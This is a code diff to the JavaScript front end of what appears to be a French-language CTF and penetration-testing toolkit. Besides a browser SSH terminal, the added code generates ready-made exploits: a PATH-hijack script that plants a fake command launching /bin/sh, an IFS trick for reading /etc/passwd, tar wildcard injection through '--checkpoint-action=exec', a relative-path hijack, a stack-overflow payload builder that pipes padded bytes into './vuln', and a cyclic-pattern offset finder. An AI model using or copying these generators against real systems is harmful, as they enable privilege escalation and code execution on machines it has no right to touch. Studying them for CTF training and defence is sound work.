@@ -1623,6 +1623,102 @@ $("#network-stream-list").addEventListener("click", (ev) => {
   followNetworkStream($("#network-file").value, +btn.dataset.streamIndex);
 });
 
+// ── Terminal SSH partagé (App - Script & App - Système) ────────────────
+function makeSshTerminal(prefix) {
+  const q = s => document.getElementById(`${prefix}-ssh-${s}`);
+  const term = q("term");
+  if (!term) return;
+  let ws = null, connected = false;
+  const setStatus = (cls, txt) => { const el = q("status"); el.className = "status" + (cls ? " " + cls : ""); el.textContent = txt; };
+  function append(text) {
+    const atBottom = term.scrollHeight - term.scrollTop - term.clientHeight < 40;
+    term.textContent += text;
+    if (atBottom) term.scrollTop = term.scrollHeight;
+  }
+  // terminal simple (pas de xterm.js) : on retire les séquences ANSI pour
+  // garder un affichage lisible des invites et sorties.
+  function stripAnsi(t) {
+    return t.replace(/\x1b\[[0-9;?]*[ -/]*[@-~]/g, "")
+            .replace(/\x1b\][^\x07\x1b]*(\x07|\x1b\\)/g, "")
+            .replace(/[\x00\x07\x08]/g, "").replace(/\r/g, "");
+  }
+  q("connect").addEventListener("click", () => {
+    if (ws) { try { ws.close(); } catch { /* déjà fermé */ } }
+    setStatus("", "connexion…");
+    const proto = location.protocol === "https:" ? "wss" : "ws";
+    ws = new WebSocket(`${proto}://${location.host}/api/ssh/ws`);
+    ws.onopen = () => ws.send(JSON.stringify({ action: "connect", host: q("host").value.trim(), port: +q("port").value || 22, user: q("user").value.trim(), password: q("pass").value }));
+    ws.onmessage = (ev) => {
+      const m = JSON.parse(ev.data);
+      if (m.type === "status") {
+        connected = !!m.connected;
+        if (m.connected) { setStatus("connected", `connecté ${m.host}:${m.port}`); append(`── connecté à ${m.host}:${m.port} ──\n`); }
+        else { setStatus("error", "déconnecté"); append(`── déconnecté : ${m.reason || ""} ──\n`); }
+      } else if (m.type === "recv") {
+        append(stripAnsi(atob(m.data)));
+      } else if (m.type === "error") {
+        append(`[erreur] ${m.message}\n`);
+      }
+    };
+    ws.onclose = () => { connected = false; setStatus("", "déconnecté"); };
+  });
+  q("close").addEventListener("click", () => { if (ws) { try { ws.send(JSON.stringify({ action: "close" })); } catch { /* */ } } });
+  function send() {
+    if (!ws || !connected) { append("── pas connecté ──\n"); return; }
+    ws.send(JSON.stringify({ action: "data", data: q("cmd").value + "\n" }));
+    q("cmd").value = "";
+  }
+  q("send").addEventListener("click", send);
+  q("cmd").addEventListener("keydown", (e) => { if (e.key === "Enter") { e.preventDefault(); send(); } });
+}
+makeSshTerminal("scr");
+makeSshTerminal("sys");
+
+// Exploit App - Script : détournement de PATH + astuces d'env.
+$("#btn-scr-hijack")?.addEventListener("click", () => {
+  const cmd = $("#scr-hijack-cmd").value.trim() || "ls";
+  const dir = $("#scr-hijack-dir").value.trim() || "/tmp";
+  const payload = $("#scr-hijack-payload").value.trim() || "/bin/sh";
+  const bin = $("#scr-hijack-bin").value.trim() || "./vuln";
+  $("#scr-hijack-out").textContent = [
+    `cd ${dir}`,
+    `cat > ${cmd} <<'EOF'`,
+    `#!/bin/sh`,
+    payload,
+    `EOF`,
+    `chmod +x ${cmd}`,
+    `export PATH=${dir}:$PATH`,
+    bin,
+  ].join("\n");
+});
+const SCR_TIPS = {
+  ifs: [
+    "# IFS = séparateur de champs : utile si l'espace est filtré",
+    "# ex: lire /etc/passwd sans espace",
+    "IFS=,;cmd=$'cat,/etc/passwd';$cmd",
+    "# ou passer un chemin avec / découpé via IFS=/",
+  ].join("\n"),
+  wildcard: [
+    "# Injection par wildcard : le script fait `tar cf x.tar *` (ou chown/rsync)",
+    "# dans un dossier où tu écris. Crée des fichiers dont le nom = une option.",
+    "echo 'cat /flag' > run.sh; chmod +x run.sh",
+    "touch -- '--checkpoint=1'",
+    "touch -- '--checkpoint-action=exec=sh run.sh'",
+    "# au prochain `tar cf ... *`, run.sh s'exécute",
+  ].join("\n"),
+  relative: [
+    "# Le binaire appelle une commande/fichier sans chemin absolu.",
+    "# Mets ta version en tête du PATH (voir le détournement de PATH ci-dessus),",
+    "# ou lance-le depuis un dossier que tu contrôles :",
+    "cd /tmp && echo 'cat /flag' > ./config && /chemin/vers/le/binaire",
+  ].join("\n"),
+};
+$("#view-appscript")?.addEventListener("click", (ev) => {
+  const btn = ev.target.closest("button.tile[data-scr]");
+  if (!btn) return;
+  $("#scr-tips-out").textContent = SCR_TIPS[btn.dataset.scr] || "";
+});
+
 // ── APP - SCRIPT (générateurs locaux, aucun appel serveur) ─────────────
 function revShells(h, p) {
   return {
@@ -1701,6 +1797,70 @@ $("#view-appsysteme")?.addEventListener("click", (ev) => {
   const btn = ev.target.closest("button.tile[data-sys]");
   if (!btn) return;
   $("#sys-out").textContent = sysCmds(btn.dataset.sys, $("#sys-lhost").value.trim());
+});
+
+// ── APP - SYSTÈME : constructeur d'overflow + motif cyclique ───────────
+function overflowBytesHex(valStr, le) {
+  let s = valStr.trim().toLowerCase();
+  let hex = s.startsWith("0x") ? s.slice(2) : (parseInt(s, 10) || 0).toString(16);
+  if (hex.length % 2) hex = "0" + hex;
+  let bytes = hex.match(/../g) || ["00"];        // ordre big-endian (poids fort d'abord)
+  while (bytes.length < 4) bytes.unshift("00");   // au moins 4 octets
+  return (le ? bytes.slice().reverse() : bytes);  // little-endian = inversé
+}
+$("#btn-sys-overflow")?.addEventListener("click", () => {
+  const offset = Math.max(0, parseInt($("#sys-of-offset").value, 10) || 0);
+  const padChar = ($("#sys-of-pad").value || "A")[0] || "A";
+  const vraw = $("#sys-of-value").value.trim() || "0xdeadbeef";
+  const bin = $("#sys-of-bin").value.trim() || "./vuln";
+  const le = $("#sys-of-le").checked;
+  const inter = $("#sys-of-interactive").checked;
+  const esc = overflowBytesHex(vraw, le).map(b => "\\x" + b).join("");
+  const pyExpr = `import sys;sys.stdout.buffer.write(b"${padChar}"*${offset} + b"${esc}")`;
+  const py = `python3 -c '${pyExpr}'`;
+  const run = inter ? `(${py}; cat) | ${bin}` : `${py} | ${bin}`;
+  $("#sys-overflow-out").textContent = [
+    `# ${offset} x '${padChar}' puis la valeur ${vraw} en ${le ? "little-endian" : "big-endian"}`,
+    run,
+    ``,
+    `# sans python :`,
+    `printf '${padChar.repeat(offset)}${esc}' | ${bin}`,
+  ].join("\n");
+});
+
+function deBruijn(alphabet, n, length) {
+  const k = alphabet.length;
+  const a = new Array(k * n + 1).fill(0);
+  const seq = [];
+  (function db(t, p) {
+    if (seq.length >= length) return;
+    if (t > n) {
+      if (n % p === 0) for (let j = 1; j <= p && seq.length < length; j++) seq.push(alphabet[a[j]]);
+    } else {
+      a[t] = a[t - p]; db(t + 1, p);
+      for (let j = a[t - p] + 1; j < k && seq.length < length; j++) { a[t] = j; db(t + 1, t); }
+    }
+  })(1, 1);
+  return seq.join("");
+}
+const CYC_ALPHA = "abcdefghijklmnopqrstuvwxyz";
+function cyclic(length) { return deBruijn(CYC_ALPHA, 4, length); }
+$("#btn-sys-cyclic")?.addEventListener("click", () => {
+  const len = Math.min(400000, Math.max(1, parseInt($("#sys-cyc-len").value, 10) || 200));
+  $("#sys-cyclic-out").textContent = cyclic(len);
+});
+$("#btn-sys-cyclic-find")?.addEventListener("click", () => {
+  let v = $("#sys-cyc-find").value.trim();
+  let sub = v;
+  if (/^0x[0-9a-f]+$/i.test(v)) {          // valeur lue au crash : octets en little-endian -> ordre mémoire
+    let h = v.slice(2); if (h.length % 2) h = "0" + h;
+    sub = (h.match(/../g) || []).reverse().map(b => String.fromCharCode(parseInt(b, 16))).join("");
+  }
+  const pat = cyclic(100000);
+  const idx = pat.indexOf(sub);
+  $("#sys-cyclic-out").textContent = idx < 0
+    ? `Introuvable dans le motif (vérifie la valeur / l'endianness). Sous-chaîne cherchée : ${JSON.stringify(sub)}`
+    : `Offset = ${idx} octets avant d'atteindre la cible.\n(sous-chaîne ${JSON.stringify(sub)} trouvée à ${idx})`;
 });
 
 // ── CRACKING ───────────────────────────────────────────────────────────
